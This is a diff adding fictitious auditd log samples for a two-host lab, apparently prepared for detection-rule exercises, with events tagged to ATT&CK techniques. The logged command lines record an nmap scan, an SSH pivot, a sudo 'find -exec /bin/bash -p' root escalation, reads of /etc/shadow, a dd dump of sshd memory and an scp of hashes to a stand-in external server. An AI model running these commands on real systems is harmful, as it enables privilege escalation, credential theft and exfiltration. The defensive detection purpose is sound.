@@ -1,0 +1,25 @@
+# Sample auditd events (forwarded to syslog by audisp-syslog) from both hosts of the lab
+# Fictitious lab data. Audit rules loaded on ubuntu-target:
+#   -w /etc/shadow -p r -k shadow_read
+#   -a always,exit -F arch=b64 -S execve -k exec
+# The attacker exfiltrates to a fictitious external server (203.0.113.50, documentation range).
+
+# ubuntu-victim (172.16.0.20) — john launches the scan then the SSH pivot (T1046, T1018, T1021.004)
+May 28 16:02:09 ubuntu-victim audit[3101]: type=EXECVE msg=audit(1748448129.512:1201): argc=4 a0="nmap" a1="-sS" a2="-T4" a3="172.16.0.0/24"
+May 28 16:03:40 ubuntu-victim audit[3120]: type=EXECVE msg=audit(1748448220.087:1214): argc=2 a0="ssh" a1="john@172.16.0.30"
+
+# ubuntu-target (172.16.0.30) — legitimate reads of /etc/shadow (must not raise an alert)
+May 28 15:41:07 ubuntu-target audit[1904]: type=SYSCALL msg=audit(1748446867.201:880): arch=c000003e syscall=257 success=yes exit=5 ppid=702 pid=1904 auid=4294967295 uid=0 gid=0 euid=0 comm="sshd" exe="/usr/sbin/sshd" key="shadow_read"
+May 28 16:03:41 ubuntu-target audit[2211]: type=SYSCALL msg=audit(1748448221.004:1302): arch=c000003e syscall=257 success=yes exit=3 ppid=2210 pid=2211 auid=4294967295 uid=0 gid=42 euid=0 comm="unix_chkpwd" exe="/usr/sbin/unix_chkpwd" key="shadow_read"
+
+# [4] Root shell spawned by find through sudo (T1548.003)
+May 28 16:04:22 ubuntu-target audit[2252]: type=EXECVE msg=audit(1748448262.330:1318): argc=6 a0="/usr/bin/find" a1="/" a2="-exec" a3="/bin/bash" a4="-p" a5=";"
+May 28 16:04:22 ubuntu-target audit[2253]: type=EXECVE msg=audit(1748448262.341:1319): argc=2 a0="/bin/bash" a1="-p"
+
+# [5] Credential dumping as root: /etc/shadow (T1003.008) and sshd process memory (T1003.007)
+May 28 16:05:03 ubuntu-target audit[2280]: type=EXECVE msg=audit(1748448303.118:1330): argc=2 a0="cat" a1="/etc/shadow"
+May 28 16:05:03 ubuntu-target audit[2280]: type=SYSCALL msg=audit(1748448303.118:1331): arch=c000003e syscall=257 success=yes exit=3 ppid=2253 pid=2280 auid=1001 uid=0 gid=0 euid=0 comm="cat" exe="/usr/bin/cat" key="shadow_read"
+May 28 16:05:41 ubuntu-target audit[2291]: type=EXECVE msg=audit(1748448341.776:1342): argc=5 a0="dd" a1="if=/proc/702/mem" a2="of=/tmp/.s.bin" a3="bs=4096" a4="skip=1024"
+
+# [6] Hashes sent to the attacker's external server
+May 28 16:06:12 ubuntu-target audit[2305]: type=EXECVE msg=audit(1748448372.402:1355): argc=3 a0="scp" a1="/tmp/.h" a2="loot@203.0.113.50:/srv/drop/"
